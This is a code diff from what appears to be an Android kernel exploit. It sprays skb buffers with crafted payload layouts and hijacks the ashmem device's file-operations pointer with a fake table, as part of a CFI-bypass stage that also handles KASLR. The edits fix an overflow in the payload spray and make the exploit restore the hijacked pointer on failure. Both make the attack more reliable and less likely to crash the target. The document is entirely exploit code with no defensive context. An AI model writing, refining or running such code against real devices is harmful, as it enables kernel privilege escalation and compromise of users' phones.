@@ -192,7 +192,13 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
 #if defined(SLIDE_P0_OFFSET_CANDIDATES)
   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
     slide_bank_payload_base = payload_base;
-    for (size_t chunk = 0; chunk < SKB_SEND_SIZE; chunk += ORDER3_SIZE) {
+    /* Stamp only chunks that fully fit: SKB_SEND_SIZE (0x8e80) is not a
+     * multiple of ORDER3_SIZE (0x8000), so `chunk < SKB_SEND_SIZE` ran a
+     * second partial chunk and wrote the layout ~0x4718 bytes past skb_buf.
+     * Mirrors the guarded FOPS loop below. */
+    for (size_t chunk = 0;
+         chunk + SKB_FRAG_BIAS + ORDER3_SIZE <= SKB_SEND_SIZE;
+         chunk += ORDER3_SIZE) {
       unsigned char *p = skb_buf + chunk + SKB_FRAG_BIAS;
       memcpy(p + P0_ORACLE_GATE_PAGE_OFF, "RMG-P0-ORACLE-GATE", 18);
       for (size_t slot = 0; slot < SLIDE_BANK_SLOTS; slot++) {
@@ -670,6 +676,7 @@ int try_cfi_stage(void) {
   cfi_attempts++;
   int fd = open_ashmem_device();
   int dirty = 0;
+  int armed = 0;
   int can_read_back = 0;
 
   if (fd < 0) {
@@ -755,6 +762,11 @@ int try_cfi_stage(void) {
     goto fail;
   }
 
+  /* pre_fops == fake_fops is proven above: misc_fops already points at our
+   * data page, so every failure from here on must restore it.  `dirty` is only
+   * set after the scratch write succeeds, so gating the fail: restore on
+   * `dirty` left the slot hijacked when audit/scratch/write failed first. */
+  armed = 1;
   if (!audit_fake_fops_table(fd)) {
     cfi_last_step = 12;
     cfi_last_errno = errno;
@@ -950,7 +962,7 @@ int try_cfi_stage(void) {
   return 0;
 
 fail:
-  if (dirty) {
+  if (dirty || armed) {
     uint64_t original_fops_fail = data_addr(ASHMEM_FOPS);
     if (kaslr_done) {
       original_fops_fail = canon_addr(ASHMEM_FOPS);
